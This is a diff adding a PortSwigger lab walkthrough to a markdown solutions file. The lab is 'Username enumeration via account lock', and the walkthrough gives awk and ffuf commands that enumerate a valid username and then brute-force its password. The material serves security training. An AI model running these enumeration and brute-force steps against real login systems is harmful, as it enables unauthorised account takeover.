@@ -145,6 +145,36 @@ This lab is vulnerable due to a logic flaw in its password brute-force protectio
 
 </details>
 
+<details>
+<summary>
+
+### Practitioner [lab](https://portswigger.net/web-security/authentication/password-based/lab-username-enumeration-via-account-lock):<br>Username enumeration via account lock
+
+</summary>
+
+This lab is vulnerable to username enumeration. It uses account locking, but this contains a logic flaw. To solve the lab, enumerate a valid username, brute-force this user's password, then access their account page.
+
+- [Candidate usernames](https://portswigger.net/web-security/authentication/auth-lab-usernames)
+- [Candidate passwords](https://portswigger.net/web-security/authentication/auth-lab-passwords)
+
+- Solution 
+    
+    1. Create a list of usernames duplicated 5x.
+        ```sh
+        awk '{print $0 "\n" $0 "\n" $0 "\n" $0 "\n" $0}' usernames.txt > usernames5x.txt
+        ```
+    2. Fuzz for username. Look for something that stands out.
+        ```sh
+        ffuf -w usernames5x.txt:FUZZ -request request.txt -c
+        ```
+    3. Fuzz for password after enumerating s username. Look for something that stands out.
+        ```sh
+        ffuf -w passwords.txt:FUZZ -request request.txt -c
+        ```
+    4. Log in with the with the enumerated credentials.
+
+</details>
+
 ## multi-factor
 
 <details>
